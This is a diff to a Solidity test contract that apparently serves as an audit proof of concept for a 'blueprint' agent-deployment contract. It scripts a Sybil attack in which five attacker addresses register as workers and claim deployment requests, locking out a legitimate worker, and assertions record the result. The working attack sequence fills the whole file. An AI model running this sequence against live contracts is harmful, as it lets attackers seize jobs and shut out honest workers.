@@ -4,66 +4,102 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_108_L02_r1 is ExhibitHarness {
-    address private constant USER = address(0xBEEF);
-    address private constant LEGIT_WORKER = address(0xC0FFEE);
-    address private constant ATTACKER1 = address(0xA11CE1);
-    address private constant ATTACKER2 = address(0xA11CE2);
-    address private constant ATTACKER3 = address(0xA11CE3);
+    uint256 private constant SWARM = 5;
 
-    function _createRequest(bytes32 pid) private returns (bytes32 req) {
-        vm.prank(USER);
-        req = blueprint.createProjectIDAndDeploymentRequest(
-            pid, "base64Proposal", "https://server.example"
-        );
+    bytes32[] private _projects;
+    bytes32[] private _requests;
+    address[] private _attackers;
+
+    function _setupPayment() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
     }
 
-    function _claim(bytes32 pid, bytes32 req, address worker) private {
-        vm.prank(worker);
-        blueprint.submitDeploymentRequest(pid, req);
+    function _createRequests() private {
+        address user = address(0x1234);
+        mockToken.mint(user, 1000e18);
+
+        vm.prank(user);
+        mockToken.approve(address(blueprint), type(uint256).max);
+
+        for (uint256 i = 0; i < SWARM + 1; i++) {
+            bytes32 pid = bytes32(uint256(0x1000 + i));
+
+            vm.prank(user);
+            bytes32 rid = blueprint.createAgentWithToken(
+                pid,
+                "proposal",
+                address(0),
+                "https://server",
+                address(mockToken)
+            );
+
+            _projects.push(pid);
+            _requests.push(rid);
+        }
     }
 
-    function _claimData(bytes32 pid, bytes32 req) private pure returns (bytes memory) {
-        return abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, req);
+    function _registerAndClaimSwarm() private {
+        for (uint256 i = 0; i < SWARM; i++) {
+            address attacker = vm.addr(0xB0B + i);
+            _attackers.push(attacker);
+
+            vm.prank(attacker);
+            blueprint.setWorkerPublicKey(bytes("key"));
+        }
+
+        for (uint256 i = 0; i < SWARM; i++) {
+            vm.prank(_attackers[i]);
+            blueprint.submitDeploymentRequest(_projects[i + 1], _requests[i + 1]);
+        }
     }
 
-    function _sybilClaimThree() private returns (bytes32 pid, bytes32 req) {
-        bytes32 p1 = keccak256(bytes("attack1"));
-        _claim(p1, _createRequest(p1), ATTACKER1);
-
-        bytes32 p2 = keccak256(bytes("attack2"));
-        _claim(p2, _createRequest(p2), ATTACKER2);
-
-        pid = keccak256(bytes("attack3"));
-        req = _createRequest(pid);
-
-        uint256 g = gasleft();
-        _claim(pid, req, ATTACKER3);
-        _impact("claim_gas", g - gasleft());
+    function _deployWorker(bytes32 requestID) private view returns (address) {
+        (, address worker) = blueprint.requestDeploymentStatus(requestID);
+        return worker;
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        bytes32 pidBefore = keccak256(bytes("before"));
-        bytes32 reqBefore = _createRequest(pidBefore);
+        _setupPayment();
+        _createRequests();
 
-        vm.prank(LEGIT_WORKER);
+        address legitWorker = address(0xCAFE);
+
+        vm.prank(legitWorker);
         bool okBefore = _probe(
-            "legitWorkerClaimsFreshRequest",
+            "legitWorkerClaim",
             address(blueprint),
-            _claimData(pidBefore, reqBefore)
+            abi.encodeWithSignature(
+                "submitDeploymentRequest(bytes32,bytes32)",
+                _projects[0],
+                _requests[0]
+            )
         );
-        assertTrue(okBefore, "legitimate claim before attack should succeed");
+        assertTrue(okBefore, "legit worker could not claim before attack");
 
-        (bytes32 pidAfter, bytes32 reqAfter) = _sybilClaimThree();
+        _registerAndClaimSwarm();
 
-        vm.prank(LEGIT_WORKER);
+        for (uint256 i = 0; i < SWARM; i++) {
+            assertEq(
+                _deployWorker(_requests[i + 1]),
+                _attackers[i],
+                "swarm did not claim request"
+            );
+        }
+
+        vm.prank(legitWorker);
         bool okAfter = _probe(
-            "legitWorkerClaimsFreshRequest",
+            "legitWorkerClaim",
             address(blueprint),
-            _claimData(pidAfter, reqAfter)
+            abi.encodeWithSignature(
+                "submitDeploymentRequest(bytes32,bytes32)",
+                _projects[1],
+                _requests[1]
+            )
         );
-        assertFalse(okAfter, "legitimate claim after Sybil capture should revert");
+        assertFalse(okAfter, "legit worker claimed after swarm attack");
     }
 }
